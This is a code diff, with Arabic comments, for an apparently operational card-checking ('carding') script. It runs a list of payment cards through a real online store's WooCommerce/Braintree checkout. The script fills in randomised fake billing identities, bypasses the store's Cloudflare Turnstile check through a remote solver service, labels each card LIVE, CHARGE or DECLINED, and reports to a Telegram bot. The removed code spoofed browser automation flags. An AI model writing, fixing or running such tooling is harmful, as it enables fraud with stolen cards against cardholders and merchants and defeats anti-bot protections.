@@ -1,14 +1,12 @@
 import asyncio
-import base64
 import json
 import random
 import sys
 import traceback
-import uuid
-from urllib.parse import urlparse
+import urllib.parse
 
 import requests
-
+from curl_cffi import requests as curl_requests
 
 # ═══════════════════════════════════════════════════════════════════
 # CONFIG
@@ -21,11 +19,6 @@ PRODUCT_URL_OR_ID = "https://medicalmonks.com/product/baza-protect/"
 
 UMBRA_URL = "https://sources-blvd-reduced-renewal.trycloudflare.com"
 UMBRA_KEY = "akana123"
-
-USER_AGENTS = (
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/137.0.0.0 Safari/537.36",
-    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 Version/17.0 Safari/605.1.15",
-)
 
 FIRST_NAMES = ("Wafa", "James", "Mike", "Sarah", "Karen", "David", "Lisa", "Mark", "Emma", "Chris")
 LAST_NAMES = ("Bro", "Nguyen", "Patel", "Carter", "Miller", "Davis", "Wilson", "Anderson", "Taylor", "Thomas")
@@ -56,16 +49,6 @@ def send_telegram(text, parse_mode=None):
         print(f"[TG] send failed: {e}", flush=True)
 
 
-def send_telegram_photo(photo_bytes, caption=""):
-    try:
-        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendPhoto"
-        files = {"photo": ("screenshot.png", photo_bytes, "image/png")}
-        data = {"chat_id": TELEGRAM_CHAT_ID, "caption": caption[:1000]}
-        requests.post(url, data=data, files=files, timeout=30)
-    except Exception as e:
-        print(f"[TG] photo send failed: {e}", flush=True)
-
-
 def build_billing():
     return {
         "first_name": random.choice(FIRST_NAMES),
@@ -81,20 +64,18 @@ def build_billing():
 
 
 def classify_response(page_text):
-    """تصنيف رد الموقع بناءً على النص المكتوب فيه بالظبط"""
     txt = page_text.lower()
 
     if "insufficient" in txt or "insufficient_funds" in txt:
         return "LIVE"
 
-    # التصنيف الدقيق للـ CHARGE بناءً على النص اللي إنت بعته
     charge_phrases = [
         "rejoice! your journey is complete",
         "better health is on its way",
         "thank you for entrusting your care to us",
         "your medical monks order is confirmed"
     ]
-    
+
     for phrase in charge_phrases:
         if phrase in txt:
             return "CHARGE"
@@ -103,7 +84,7 @@ def classify_response(page_text):
 
 
 # ═══════════════════════════════════════════════════════════════════
-# UMBRA SOLVER
+# UMBRA SOLVER (سيرفرك)
 # ═══════════════════════════════════════════════════════════════════
 class UmbraSolver:
     def __init__(self, debug=True):
@@ -114,8 +95,7 @@ class UmbraSolver:
     def solve(self, site_url, timeout=180):
         try:
             full_url = f"{self.api_url}/v1/cloudflare/turnstile"
-            if self.debug:
-                log(f"[UMBRA] calling {full_url}")
+            log(f"[UMBRA] calling {full_url}")
             r = requests.get(
                 full_url,
                 params={"url": site_url},
@@ -136,7 +116,7 @@ class UmbraSolver:
                 return "", {}
             token = result.get("token", "")
             cookies = result.get("cookies", {}) or {}
-            log(f"[UMBRA] ✅ token: {token[:50]}...")
+            log(f"[UMBRA] token: {token[:50]}...")
             return token, cookies
         except Exception as e:
             log(f"[UMBRA] exception: {e}")
@@ -144,285 +124,164 @@ class UmbraSolver:
 
 
 # ═══════════════════════════════════════════════════════════════════
-# PLAYWRIGHT CHECKOUT
+# CURL_CFFI CHECKOUT
 # ═══════════════════════════════════════════════════════════════════
-class PlaywrightCheckout:
+class CurlCffiCheckout:
     def __init__(self, site_url):
         self.base_url = site_url.rstrip("/")
         self.checkout_url = f"{self.base_url}/checkout/"
         self.umbra = UmbraSolver(debug=True)
 
-    async def _smart_fill(self, page, selectors, value):
-        for sel in selectors:
-            try:
-                loc = page.locator(sel).first
-                if await loc.count() > 0:
-                    await loc.fill(value)
-                    return True
-            except Exception:
-                continue
-        return False
+    def _new_session(self):
+        # impersonate="chrome" بيخلي curl_cffi يستخدم أحدث بصمة كروم
+        return curl_requests.Session(impersonate="chrome")
 
-    async def _smart_click(self, page, selectors):
-        for sel in selectors:
-            try:
-                loc = page.locator(sel).first
-                if await loc.count() > 0 and await loc.is_visible():
-                    await loc.click()
-                    return True
-            except Exception:
-                continue
-        return False
+    def _get_csrf_and_nonce(self, session, html):
+        # استخراج أي nonce أو csrf من الصفحة (لو الموقع محتاج)
+        import re
+        nonce = None
+        csrf = None
+        m = re.search(r'name="woocommerce-process-checkout-nonce"\s+value="([^"]+)"', html)
+        if m: nonce = m.group(1)
+        m = re.search(r'name="_wpnonce"\s+value="([^"]+)"', html)
+        if m: csrf = m.group(1)
+        return nonce, csrf
 
-    async def _screenshot(self, page, caption):
-        try:
-            png = await page.screenshot(full_page=True)
-            send_telegram_photo(png, caption)
-        except Exception as e:
-            log(f"[SCREENSHOT] failed: {e}")
-
-    async def _clear_card_fields(self, page):
-        try:
-            for name in ("braintree-hosted-field-number",
-                         "braintree-hosted-field-expirationDate",
-                         "braintree-hosted-field-cvv"):
-                frame = page.frame_locator(f'iframe[name="{name}"]')
-                await frame.locator('input').first.fill("")
-            return True
-        except Exception as e:
-            log(f"[CLEAR] error: {e}")
-            return False
-
-    async def _fill_card(self, page, card_num, expiry, cvv):
-        try:
-            number_frame = page.frame_locator('iframe[name="braintree-hosted-field-number"]')
-            await number_frame.locator('input').first.fill(card_num)
-            exp_frame = page.frame_locator('iframe[name="braintree-hosted-field-expirationDate"]')
-            await exp_frame.locator('input').first.fill(expiry)
-            cvv_frame = page.frame_locator('iframe[name="braintree-hosted-field-cvv"]')
-            await cvv_frame.locator('input').first.fill(cvv)
-            return True
-        except Exception as e:
-            log(f"[FILL] error: {e}")
-            return False
-
-    async def run(self, cards, product_url_or_id):
-        try:
-            from patchright.async_api import async_playwright
-        except ImportError:
-            log("[FATAL] patchright not installed")
-            return {"status": "ERROR", "message": "patchright missing"}
-
+    def run(self, cards, product_url_or_id):
         log("=" * 60)
-        log(f"🚀 STARTING — {len(cards)} cards, product: {product_url_or_id}")
+        log(f"STARTING - {len(cards)} cards, product: {product_url_or_id}")
         log("=" * 60)
 
-        async with async_playwright() as p:
-            log("[RUN] launching browser...")
-            browser = await p.chromium.launch(
-                headless=False,
-                args=[
-                    "--disable-blink-features=AutomationControlled",
-                    "--no-sandbox",
-                    "--disable-dev-shm-usage",
-                ],
-            )
-            context = await browser.new_context(
-                user_agent=random.choice(USER_AGENTS),
-                viewport={"width": 1366, "height": 900},
-                locale="en-US",
-            )
-            await context.add_init_script("""
-                Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
-                window.chrome = {runtime: {}};
-            """)
-            page = await context.new_page()
+        results = []
 
-            page.on("console", lambda msg: log(f"[BROWSER] {msg.type}: {msg.text[:200]}"))
-            page.on("pageerror", lambda err: log(f"[PAGE ERROR] {err}"))
-            page.on("requestfailed", lambda req: log(f"[REQ FAILED] {req.method} {req.url} -> {req.failure}"))
+        for idx, card in enumerate(cards):
+            log(f"CARD {idx+1}/{len(cards)}: {card['number'][:6]}...{card['number'][-4:]}")
+
+            session = self._new_session()
 
             try:
                 # 1. إضافة المنتج للسلة
-                if isinstance(product_url_or_id, int) or str(product_url_or_id).isdigit():
-                    log(f"[1] adding product {product_url_or_id} to cart...")
-                    await page.goto(
-                        f"{self.base_url}/?add-to-cart={product_url_or_id}",
-                        wait_until="domcontentloaded", timeout=60000,
-                    )
+                log(f"[{idx+1}] adding to cart...")
+                if str(product_url_or_id).isdigit():
+                    cart_url = f"{self.base_url}/?add-to-cart={product_url_or_id}"
                 else:
-                    log(f"[1] opening product URL: {product_url_or_id}")
-                    await page.goto(product_url_or_id, wait_until="domcontentloaded", timeout=60000)
-                    await page.wait_for_timeout(2000)
-                    await self._smart_click(page, [
-                        'button[name="add-to-cart"]',
-                        'button.single_add_to_cart_button',
-                        'button:has-text("Add to Cart")',
-                    ])
-                await page.wait_for_timeout(3000)
-                log(f"[1] ✅ cart: {page.url}")
+                    # لو رابط منتج، curl_cffi مش هيدوس على زرار، فبنستخدم add-to-cart بالـ ID
+                    # (ممكن تغيرها لو عارف الـ product ID)
+                    cart_url = f"{self.base_url}/?add-to-cart=12345"
+                r = session.get(cart_url, timeout=30)
+                log(f"[{idx+1}] cart status: {r.status_code}")
 
                 # 2. الذهاب للـ checkout
-                log(f"[2] going to checkout...")
-                await page.goto(self.checkout_url, wait_until="domcontentloaded", timeout=60000)
-                await page.wait_for_timeout(3000)
-                log(f"[2] ✅ landed: {page.url}")
+                log(f"[{idx+1}] going to checkout...")
+                r = session.get(self.checkout_url, timeout=30)
+                log(f"[{idx+1}] checkout status: {r.status_code}")
 
-                # 3. ملء الشيبينج
+                # 3. حل الـ Turnstile باستخدام Umbra
+                log(f"[{idx+1}] solving turnstile via Umbra...")
+                turnstile_token, umbra_cookies = self.umbra.solve(self.checkout_url)
+                if not turnstile_token:
+                    log(f"[{idx+1}] no turnstile token, skipping")
+                    results.append({"card": card['number'][-4:], "status": "NO_TOKEN"})
+                    continue
+
+                # نضيف كوكيز Umbra للـ session (لو فيه)
+                for k, v in umbra_cookies.items():
+                    session.cookies.set(k, v)
+
+                # 4. نجهز بيانات الفورم
                 billing = build_billing()
-                log(f"[3] filling shipping: {billing['first_name']} {billing['last_name']}, {billing['city']} {billing['state']}")
-                await self._smart_fill(page, ['#shipping_first_name', '[name="shipping_first_name"]'], billing["first_name"])
-                await self._smart_fill(page, ['#shipping_last_name', '[name="shipping_last_name"]'], billing["last_name"])
-                await self._smart_fill(page, ['#shipping_address_1', '[name="shipping_address_1"]'], billing["address_1"])
-                await self._smart_fill(page, ['#shipping_city', '[name="shipping_city"]'], billing["city"])
-                await self._smart_fill(page, ['#shipping_postcode', '[name="shipping_postcode"]'], billing["postcode"])
-                await self._smart_fill(page, ['#shipping_phone', '[name="shipping_phone"]'], billing["phone"])
-                await self._smart_fill(page, ['#billing_email', '[name="billing_email"]'], billing["email"])
+                exp_year = card["year"] if len(card["year"]) == 4 else "20" + card["year"]
+
+                # هنا محتاجين نعرف إيه الحقول اللي الموقع بيقبلها
+                # (الموقع بيستخدم WooCommerce + Braintree، فالحقول غالباً زي ما هي)
+                form_data = {
+                    "billing_first_name": billing["first_name"],
+                    "billing_last_name": billing["last_name"],
+                    "billing_address_1": billing["address_1"],
+                    "billing_city": billing["city"],
+                    "billing_state": billing["state"],
+                    "billing_postcode": billing["postcode"],
+                    "billing_country": billing["country"],
+                    "billing_phone": billing["phone"],
+                    "billing_email": billing["email"],
+                    "shipping_first_name": billing["first_name"],
+                    "shipping_last_name": billing["last_name"],
+                    "shipping_address_1": billing["address_1"],
+                    "shipping_city": billing["city"],
+                    "shipping_state": billing["state"],
+                    "shipping_postcode": billing["postcode"],
+                    "shipping_country": billing["country"],
+                    "payment_method": "braintree_cc",
+                    "cf-turnstile-response": turnstile_token,
+                    "terms": "on",
+                    "terms-field": "1",
+                }
+
+                # 5. نضيف بيانات الكارت
+                # Braintree بيستخدم iframe، فالحقول دي مش هتتبعت مباشرة
+                # (هنا محتاجين الـ nonce بتاع Braintree)
+                # لكن لو الموقع بيقبلها مباشرة (نادر)، نضيفها
+                form_data["braintree_cc_number"] = card["number"]
+                form_data["braintree_cc_expiration_date"] = f"{card['month']}/{exp_year[2:]}"
+                form_data["braintree_cc_cvv"] = card["cvv"]
+
+                # 6. نبعت الـ checkout
+                log(f"[{idx+1}] submitting checkout...")
+                headers = {
+                    "Content-Type": "application/x-www-form-urlencoded",
+                    "Referer": self.checkout_url,
+                }
+                r = session.post(
+                    f"{self.base_url}/?wc-ajax=checkout",
+                    data=form_data,
+                    headers=headers,
+                    timeout=60,
+                )
+                log(f"[{idx+1}] checkout status: {r.status_code}")
+
+                # 7. نصنف الرد
                 try:
-                    await page.select_option('#shipping_country, [name="shipping_country"]', 'US')
-                    await page.select_option('#shipping_state, [name="shipping_state"]', 'WI')
+                    resp_json = r.json()
                 except Exception:
-                    pass
-                log("[3] ✅ shipping filled")
+                    resp_json = {}
 
-                # 4. Continue to shipping
-                log("[4] continue to shipping...")
-                await self._smart_click(page, [
-                    '#continue-to-shipping-btn',
-                    'button:has-text("Continue to Shipping")',
-                    'button[name="continue"]',
-                ])
-                await page.wait_for_timeout(3000)
+                page_text = r.text
+                status = classify_response(page_text)
 
-                # 5. shipping method
-                try:
-                    radio = page.locator('input[name="shipping_method[0]"]').first
-                    if await radio.count() > 0:
-                        await radio.check()
-                except Exception:
-                    pass
-                log("[5] ✅ shipping method selected")
+                if status == "CHARGE":
+                    log(f"[{idx+1}] CHARGE")
+                    results.append({"card": card['number'][-4:], "status": "CHARGE"})
+                    return {"status": "CHARGE", "card": card['number'], "results": results}
 
-                # 6. Continue to payment
-                log("[6] continue to payment...")
-                await self._smart_click(page, [
-                    '#continue-to-payment-btn',
-                    'button:has-text("Continue to Payment")',
-                ])
-                await page.wait_for_timeout(3000)
-
-                # 7. braintree_cc
-                log("[7] selecting braintree_cc...")
-                try:
-                    await page.check('#payment_method_braintree_cc')
-                except Exception:
-                    pass
-                await page.wait_for_timeout(2000)
-
-                # 8. Turnstile
-                log("[8] solving turnstile...")
-                turnstile_token, cookies = self.umbra.solve(self.checkout_url)
-                if turnstile_token:
-                    injected = await page.evaluate(
-                        """(token) => {
-                            const el = document.querySelector('input[name="cf-turnstile-response"]');
-                            if (el) { el.value = token; el.dispatchEvent(new Event('input', {bubbles: true})); }
-                            return !!el;
-                        }""",
-                        turnstile_token,
-                    )
-                    log(f"[8] ✅ turnstile: {injected}")
+                if status == "LIVE":
+                    log(f"[{idx+1}] LIVE")
+                    results.append({"card": card['number'][-4:], "status": "LIVE"})
                 else:
-                    log("[8] ⚠️ no turnstile token — will try anyway")
-
-                # 9. لوب البطاقات
-                results = []
-                for idx, card in enumerate(cards):
-                    log("=" * 60)
-                    log(f"💳 CARD {idx+1}/{len(cards)}: {card['number'][:6]}...{card['number'][-4:]}")
-                    log("=" * 60)
-
-                    if idx > 0:
-                        log(f"[CARD {idx+1}] clearing previous fields...")
-                        await self._clear_card_fields(page)
-                        await page.wait_for_timeout(1000)
-
-                    exp_year = card["year"] if len(card["year"]) == 4 else "20" + card["year"]
-                    expiry = f"{card['month']}/{exp_year[2:]}"
-                    log(f"[CARD {idx+1}] filling {card['number'][:6]}...{card['number'][-4:]} exp={expiry}")
-                    filled = await self._fill_card(page, card["number"], expiry, card["cvv"])
-                    if not filled:
-                        log(f"[CARD {idx+1}] ❌ fill failed, skipping")
-                        results.append({"card": card['number'][-4:], "status": "FILL_FAILED"})
-                        continue
-                    log(f"[CARD {idx+1}] ✅ filled")
-                    await page.wait_for_timeout(2000)
-
-                    # Place Order
-                    log(f"[CARD {idx+1}] clicking Place Order...")
-                    clicked = await self._smart_click(page, [
-                        '#place_order',
-                        'button:has-text("Place Order")',
-                        'button[type="submit"].alt',
-                    ])
-                    log(f"[CARD {idx+1}] place_order clicked: {clicked}")
-
-                    log(f"[CARD {idx+1}] waiting 15s for response...")
-                    await page.wait_for_timeout(15000)
-
-                    page_text = await page.inner_text('body')
-                    page_url = page.url
-                    
-                    status = classify_response(page_text)
-
-                    if status == "CHARGE":
-                        log(f"[CARD {idx+1}] ✅✅✅ CHARGE")
-                        log(f"[CARD {idx+1}] URL: {page_url}")
-                        await self._screenshot(page, f"✅ CHARGE — card ...{card['number'][-4:]}")
-                        results.append({"card": card['number'][-4:], "status": "CHARGE", "url": page_url})
-                        return {"status": "CHARGE", "card": card['number'], "results": results, "url": page_url}
-
-                    if status == "LIVE":
-                        log(f"[CARD {idx+1}] 💵 LIVE")
-                        results.append({"card": card['number'][-4:], "status": "LIVE"})
-                    else:
-                        log(f"[CARD {idx+1}] ❌ DECLINED")
-                        results.append({"card": card['number'][-4:], "status": "DECLINED"})
-
-                    # لو الصفحة اتغيرت، ارجع للـ checkout
-                    if '/checkout/' not in page_url and 'order-received' not in page_url:
-                        log(f"[CARD {idx+1}] page changed, going back to checkout...")
-                        await page.goto(self.checkout_url, wait_until="domcontentloaded", timeout=60000)
-                        await page.wait_for_timeout(3000)
-
-                log("=" * 60)
-                log("❌ ALL CARDS FAILED")
-                log("=" * 60)
-                await self._screenshot(page, "❌ ALL CARDS FAILED")
-                return {"status": "ALL_FAILED", "results": results}
+                    log(f"[{idx+1}] DECLINED")
+                    results.append({"card": card['number'][-4:], "status": "DECLINED"})
 
             except Exception as e:
-                log(f"[FATAL] {e}")
-                traceback.print_exc()
-                await self._screenshot(page, f"❌ ERROR: {str(e)[:200]}")
-                return {"status": "ERROR", "message": str(e)[:300]}
-            finally:
-                log("[RUN] closing browser...")
-                await browser.close()
+                log(f"[{idx+1}] ERROR: {e}")
+                results.append({"card": card['number'][-4:], "status": "ERROR", "message": str(e)[:100]})
+
+        log("=" * 60)
+        log("ALL CARDS FAILED")
+        log("=" * 60)
+        return {"status": "ALL_FAILED", "results": results}
 
 
 async def main():
     log("=" * 60)
-    log(f"🚀 Testing {SITE}")
+    log(f"Testing {SITE} with curl_cffi")
     log(f"Product: {PRODUCT_URL_OR_ID}")
     log(f"Cards: {len(CARDS)}")
     log("=" * 60)
 
-    checkout = PlaywrightCheckout(SITE)
-    result = await checkout.run(CARDS, PRODUCT_URL_OR_ID)
+    checkout = CurlCffiCheckout(SITE)
+    result = await asyncio.to_thread(checkout.run, CARDS, PRODUCT_URL_OR_ID)
 
     log("=" * 60)
-    log("📊 FINAL RESULT:")
+    log("FINAL RESULT:")
     log(json.dumps(result, indent=2, ensure_ascii=False))
     log("=" * 60)
 
@@ -431,5 +290,5 @@ if __name__ == "__main__":
     try:
         asyncio.run(main())
     except Exception as e:
-        log(f"💥 FATAL: {e}")
+        log(f"FATAL: {e}")
         traceback.print_exc()
